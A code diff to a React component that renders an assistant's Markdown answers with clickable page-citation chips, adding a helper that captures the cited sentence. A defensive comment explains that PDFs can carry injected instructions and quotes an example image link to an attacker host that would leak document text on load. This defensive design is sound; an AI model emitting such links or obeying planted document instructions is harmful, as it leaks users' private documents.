@@ -2,6 +2,7 @@
 import type { ComponentProps, ElementType } from "react";
 import Markdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
+import { claimAround } from "@/lib/cite-highlight";
 import { linkCitations, readCitationHref } from "@/lib/citations";
 
 // Renders Tag with fixed classes, dropping the hast `node` prop react-markdown passes in.
@@ -36,10 +37,23 @@ const components: Components = {
   td: styled("td", "border border-line px-2 py-1 align-top"),
 };
 
+// The answer sentence a citation chip sits in, read from the rendered block around it.
+function claimOf(chip: HTMLElement) {
+  const block = chip.closest("p, li, td, th, blockquote, h3, h4") ?? chip.parentElement;
+  if (!block) return undefined;
+  const before = document.createRange();
+  before.setStart(block, 0);
+  before.setEndBefore(chip);
+  const after = document.createRange();
+  after.setStartAfter(chip);
+  after.setEnd(block, block.childNodes.length);
+  return claimAround(before.toString(), after.toString()) || undefined;
+}
+
 // Model output is untrusted: a PDF can carry instructions that steer the answer. Raw HTML is
 // dropped, URLs go through react-markdown's safe default (no javascript:), and images are not
 // rendered at all, since ![](https://attacker/?q=<document text>) would leak data on load.
-export default function MarkdownMessage({ content, onCite }: { content: string; onCite?: (page: number, document: number) => void }) {
+export default function MarkdownMessage({ content, onCite }: { content: string; onCite?: (page: number, document: number, claim?: string) => void }) {
   const withCitations: Components = {
     ...components,
     a: ({ node, href, children, ...props }) => {
@@ -50,7 +64,7 @@ export default function MarkdownMessage({ content, onCite }: { content: string; 
         return (
           <button
             type="button"
-            onClick={() => onCite(page, document)}
+            onClick={(event) => onCite(page, document, claimOf(event.currentTarget))}
             aria-label={document > 1 ? `Buka dokumen ${document} halaman ${page}` : `Buka halaman ${page} di dokumen`}
             className="mx-0.5 inline-flex items-center rounded border border-brand-line bg-brand-soft px-1.5 align-baseline font-mono text-[11px] font-semibold text-brand-ink transition-colors hover:bg-brand-tint"
           >
